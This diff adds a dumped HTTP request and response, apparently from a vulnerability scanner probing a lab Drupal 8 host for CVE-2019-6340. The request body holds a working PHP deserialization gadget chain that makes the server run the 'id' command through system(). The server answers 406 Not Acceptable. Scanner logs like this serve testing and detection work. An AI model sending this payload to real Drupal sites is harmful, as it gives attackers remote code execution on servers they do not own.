@@ -1,0 +1,32 @@
+[CVE-2019-6340] Dumped HTTP request for http://case-7fq.lab.test:18080/node/1?_format=hal_json
+
+
+POST /node/1?_format=hal_json HTTP/1.1
+Host: case-7fq.lab.test:18080
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.11; rv:140.0) Gecko/20100101 Firefox/140.0
+Content-Length: 588
+Accept: application/hal+json
+Accept-Language: en
+Content-Type: application/hal+json
+Accept-Encoding: gzip
+
+{ "link": [ { "value": "link", "options": "O:24:\"GuzzleHttp\\Psr7\\FnStream\":2:{s:33:\"\u0000GuzzleHttp\\Psr7\\FnStream\u0000methods\";a:1:{s:5:\"close\";a:2:{i:0;O:23:\"GuzzleHttp\\HandlerStack\":3:{s:32:\"\u0000GuzzleHttp\\HandlerStack\u0000handler\";s:2:\"id\";s:30:\"\u0000GuzzleHttp\\HandlerStack\u0000stack\";a:1:{i:0;a:1:{i:0;s:6:\"system\";}}s:31:\"\u0000GuzzleHttp\\HandlerStack\u0000cached\";b:0;}i:1;s:7:\"resolve\";}}s:9:\"_fn_close\";a:2:{i:0;r:4;i:1;s:7:\"resolve\";}}" } ], "_links": { "type": { "href": "http://192.168.1.25/drupal-8.6.9/rest/type/shortcut/default" } } }
+[CVE-2019-6340] Dumped HTTP response http://case-7fq.lab.test:18080/node/1?_format=hal_json
+
+HTTP/1.1 406 Not Acceptable
+Content-Length: 45
+Cache-Control: must-revalidate, no-cache, private
+Connection: keep-alive
+Content-Language: en
+Content-Type: application/hal+json
+Date: Tue, 24 Nov 2026 15:38:38 GMT
+Expires: Sun, 19 Nov 1978 05:00:00 GMT
+Server: Apache/2.4.25 (Debian)
+Vary: 
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+X-Generator: Drupal 8 (https://www.drupal.org)
+X-Powered-By: PHP/7.2.15
+X-Ua-Compatible: IE=edge
+
+{"message":"Not acceptable format: hal_json"}
